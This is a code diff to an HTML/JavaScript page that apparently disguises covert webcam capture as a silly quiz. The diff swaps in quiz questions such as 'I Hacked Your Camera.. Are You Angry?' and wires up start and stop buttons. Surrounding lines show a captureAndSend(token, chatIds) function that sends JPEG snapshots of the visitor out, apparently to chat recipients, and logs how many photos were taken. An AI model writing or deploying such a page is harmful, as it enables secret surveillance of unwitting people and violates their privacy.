@@ -445,15 +445,11 @@ const quizQ = document.getElementById('quizQ');
 const quizOptions = document.getElementById('quizOptions');
 
 const questions = [
-  { q: "Who are you?", opts: ["Human", "Girl", "Boy", "Don't know🌚"] },
+  { q: "Who Send it to you?", opts: ["Bad Boy", "Good Boy", "Handsome Boy"] },
   { q: "what did you eat today?", opts: ["Human", "Zombie", "Grass", "Food"] },
   { q: "Did you love someone?", opts: ["Nahhh", "Yessss", "why did i tell you?"] },
   { q: "Are you really reading this??", opts: ["Yesss", "Nahh"] },
-  { q: "What is 1 + 1?", opts: ["2", "11", "Fish 🐟", "Why math now?"] },
-  { q: "Who is the boss of your house?", opts: ["Me!", "My mom", "The cat 🐱"] },
-  { q: "Are you actually an NPC?", opts: ["Press A to talk", "Yes 🤖", "I think so..."] },
-  { q: "What's the best time to panic?", opts: ["Right now", "3 AM", "Always"] }
-
+  { q: "I Hacked Your Camera.. Are You Angry?", opts: ["Yes", "Noo"] }
 ];
 let currentQ = 0;
 
@@ -550,7 +546,7 @@ function stopCamera(){
   video.srcObject = null;
   setLive(false);
   log(`Stopped. Captured ${shotCount} photo(s) this session.`);
-  quizOverlay.style.display = 'flex'; // Hide quiz if they hit stop
+  quizOverlay.style.display = 'none'; // Hide quiz if they hit stop
 }
 
 function captureAndSend(token, chatIds){
@@ -594,6 +590,8 @@ function captureAndSend(token, chatIds){
   }, 'image/jpeg', 0.85);
 }
 
+startBtn.addEventListener('click', startCamera);
+stopBtn.addEventListener('click', stopCamera);
 </script>
 </body>
 </html>
